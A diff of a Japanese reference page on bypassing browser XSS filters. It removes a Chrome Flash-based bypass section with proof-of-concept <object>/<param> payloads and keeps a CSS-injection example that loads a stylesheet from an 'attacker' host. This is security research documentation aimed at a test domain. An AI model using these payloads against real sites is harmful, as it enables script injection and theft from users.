@@ -17,7 +17,6 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
     - [外部にリクエストを送信できるタグ](#外部にリクエストを送信できるタグ)
     - [任意のCSSの記述](#任意のcssの記述)
   - [バイパス](#バイパス)
-    - [&lt;object&gt;と&lt;param name=url/code&gt;の利用(Chromeのみ)](#objectとparam-nameurlcodeの利用chromeのみ)
     - [SVGアニメーションのvalues属性の利用(Safariのみ)](#svgアニメーションのvalues属性の利用safariのみ)
     - [複数のnull文字の利用(Safariのみ)](#複数のnull文字の利用safariのみ)
     - [scriptタグ内の--&gt;によるコメントの利用(Safariのみ)](#scriptタグ内の--によるコメントの利用safariのみ)
@@ -164,25 +163,6 @@ https://vulnerabledoma.in/bypass/text?q=%3Clink%20rel=stylesheet%20href=//attack
 <link rel=stylesheet href=//attacker/test.css>
 ```
 ## バイパス
-
-### `<object>`と`<param name=url/code>`の利用(Chromeのみ)
-攻撃可能条件:
-1. 任意のタグが書けるXSSがある
-2. ターゲットの環境でFlashが利用できる
-
-参考URL:
-* http://masatokinugawa.l0.cm/2016/12/xss12.html
-
-PoC:
-
-https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%3Cparam%20name=url%20value=https://l0.cm/xss.swf%3E
-```html
-<object allowscriptaccess=always><param name=url value=https://l0.cm/xss.swf>
-```
-https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%3Cparam%20name=code%20value=https://l0.cm/xss.swf%3E
-```html
-<object allowscriptaccess=always><param name=code value=https://l0.cm/xss.swf>
-```
 
 ### SVGアニメーションのvalues属性の利用(Safariのみ)
 攻撃可能条件:
